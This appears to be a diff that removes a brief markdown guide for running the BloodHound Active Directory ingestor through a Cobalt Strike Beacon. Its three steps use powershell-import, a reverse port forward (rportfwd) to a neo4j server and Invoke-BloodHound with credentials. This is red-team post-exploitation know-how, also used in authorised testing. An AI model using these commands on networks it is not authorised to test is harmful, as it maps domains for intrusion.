@@ -1,5 +1,0 @@
-# Ingestion using Beacon Reverse Port Forwards
-
-1. Import BloodHound.ps1 using: **powershell-import \<path-to-BloodHound.ps1\>**
-2. Set up a reverse port forward in beacon: **rportfwd 7474 \<neo4j host/ip\> 7474**
-3. Run the ingestor: **powershell Invoke-BloodHound -URI http://127.0.0.1:7474 -UserPass "user:pass"**
